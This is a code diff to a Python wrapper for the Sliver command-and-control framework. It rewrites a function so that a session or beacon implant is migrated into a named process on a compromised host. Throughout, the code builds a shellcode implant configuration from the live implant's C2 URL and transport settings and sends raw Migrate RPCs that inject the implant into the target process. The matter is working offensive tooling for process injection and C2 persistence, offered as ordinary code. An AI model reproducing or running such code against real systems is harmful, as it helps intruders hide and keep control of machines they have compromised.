@@ -419,19 +419,81 @@ async def get_process_info(target_id: str, target_type: str = "session") -> tupl
         return "", ""
 
 
-async def migrate_session(session_id: str, process_name: str) -> bool:
-    """Migrate a session into a target process by name, using encoder NONE.
+async def migrate_target(target_id: str, target_type: str, process_name: str) -> bool:
+    """Migrate a session or beacon into a target process by name.
 
-    Resolves the process name to a PID via ps(), then calls the Migrate RPC
-    with raw protobuf to set Encoder=NONE (field 3) since sliver-py 0.0.19
-    is missing that field.
+    Uses raw gRPC with server-compatible proto definitions to work around
+    field number mismatches in sliver-py 0.0.19.
 
-    Returns True on success, False on failure.
+    Builds a minimal ImplantConfig from the session/beacon's live properties
+    (matching what the Sliver CLI does in GetActiveSessionConfig), rather
+    than looking up the original build config from ImplantBuilds.  The
+    server uses the config to generate shellcode for injection.
+
+    Returns True on success, raises on failure.
     """
     if not _connected or _client is None:
         raise ConnectionError("Not connected to Sliver server")
 
-    interact = await _client.interact_session(session_id)
+    from .sliver_proto import ImplantConfig, MigrateReq, MigrateResponse
+
+    if target_type == "beacon":
+        interact = await _client.interact_beacon(target_id)
+        target_obj = interact._beacon
+    else:
+        interact = await _client.interact_session(target_id)
+        target_obj = interact._session
+
+    # Build config from session/beacon properties (same approach as Sliver CLI's
+    # GetActiveSessionConfig / GetActiveBeaconConfig).
+    config = ImplantConfig()
+    config.ID = target_id
+    config.GOOS = getattr(target_obj, "OS", "windows")
+    config.GOARCH = getattr(target_obj, "Arch", "amd64")
+    config.Debug = True if target_type == "session" else False
+    config.Evasion = getattr(target_obj, "Evasion", False)
+    config.MaxConnectionErrors = 1000
+    config.ReconnectInterval = int(getattr(target_obj, "ReconnectInterval", 60))
+    config.Format = 1  # SHELLCODE
+    config.IsSharedLib = True  # CLI sets this; server overrides to false for migration
+    config.HTTPC2ConfigName = "default"  # Required — server looks this up
+
+    # Default export symbol — required for Go template rendering (main.c references
+    # Exports[0] unconditionally).  The server's Generate RPC sets this default but
+    # the Migrate RPC handler does not, so we must provide it.
+    config.exports.append("StartW")
+
+    if target_type == "beacon":
+        config.IsBeacon = True
+        config.BeaconInterval = int(getattr(target_obj, "Interval", 60))
+        config.BeaconJitter = int(getattr(target_obj, "Jitter", 30))
+
+    # Add active C2 URL and set the corresponding transport include flag
+    active_c2 = getattr(target_obj, "ActiveC2", "")
+    if active_c2:
+        c2_entry = config.C2.add()
+        c2_entry.URL = active_c2
+        c2_entry.Priority = 0
+
+    # Set transport include flags based on the active C2 transport (like CLI)
+    transport = getattr(target_obj, "Transport", "")
+    if transport:
+        transport_lower = transport.lower()
+        if "mtls" in transport_lower:
+            config.IncludeMTLS = True
+        elif "http" in transport_lower:
+            config.IncludeHTTP = True
+        elif "dns" in transport_lower:
+            config.IncludeDNS = True
+        elif "wg" in transport_lower:
+            config.IncludeWG = True
+        elif "namedpipe" in transport_lower:
+            config.IncludeNamePipe = True
+        elif "tcppivot" in transport_lower:
+            config.IncludeTCP = True
+
+    implant_name = getattr(target_obj, "Name", "")
+    logger.info(f"migrate: built config for '{implant_name}' (C2={active_c2}, transport={transport}), looking for {process_name}")
 
     # Find PID of target process
     processes = await interact.ps()
@@ -444,34 +506,44 @@ async def migrate_session(session_id: str, process_name: str) -> bool:
     if target_pid is None:
         raise RuntimeError(f"Process '{process_name}' not found on target")
 
-    # Build MigrateReq using sliver-py's proto (has Pid, Config, Request)
-    from sliver.pb.clientpb import client_pb2
+    # Build MigrateReq with server-compatible proto
+    req = MigrateReq()
+    req.Pid = target_pid
+    req.Config.CopyFrom(config)
+    req.Name = implant_name  # Server tries cached shellcode lookup by name first
+    req.ProcName = process_name
+    if target_type == "beacon":
+        req.Request.BeaconID = target_id
+        req.Request.Async = True
+    else:
+        req.Request.SessionID = target_id
+    req.Request.Timeout = 60 * 1_000_000_000  # 60s in nanoseconds
 
-    migrate_req = client_pb2.MigrateReq()
-    migrate_req.Pid = target_pid
-    # Config left empty — server resolves from implant build database
-    # Set session request fields
-    migrate_req.Request.SessionID = session_id
-    migrate_req.Request.Timeout = 60 * 1_000_000_000  # 60s
-
-    # Serialize and append missing fields:
-    # Encoder = NONE (field 3, varint wire type 0, value 0) — default, no need to append
-    # The server proto has NONE=0 as default so omitting it works correctly
-    raw = migrate_req.SerializeToString()
-
-    from sliver.pb.sliverpb import sliver_pb2
-
-    call = _client._channel.unary_unary(
+    # Send via raw gRPC
+    raw_migrate_call = _client._channel.unary_unary(
         "/rpcpb.SliverRPC/Migrate",
-        request_serializer=lambda x: x,
-        response_deserializer=sliver_pb2.Migrate.FromString,
+        request_serializer=MigrateReq.SerializeToString,
+        response_deserializer=lambda raw: raw,
     )
-    result = await call(raw, timeout=120)
+    try:
+        raw_result = await raw_migrate_call(req, timeout=60)
+    except Exception as e:
+        err_str = str(e)
+        if "record not found" in err_str or "NOT_FOUND" in err_str:
+            raise RuntimeError(
+                f"Migrate failed: server returned 'record not found' — "
+                f"check that HTTPC2 'default' profile exists on the server"
+            ) from e
+        raise
 
-    if result and result.Response and result.Response.Err:
+    result = MigrateResponse()
+    if raw_result:
+        result.ParseFromString(raw_result)
+
+    if result.Response and result.Response.Err:
         raise RuntimeError(f"Migrate failed: {result.Response.Err}")
 
-    logger.info(f"Session {session_id[:8]} migrated to {process_name} (PID {target_pid})")
+    logger.info(f"{target_type.capitalize()} {target_id[:8]} migrated to {process_name} (PID {target_pid})")
     return True
 
 
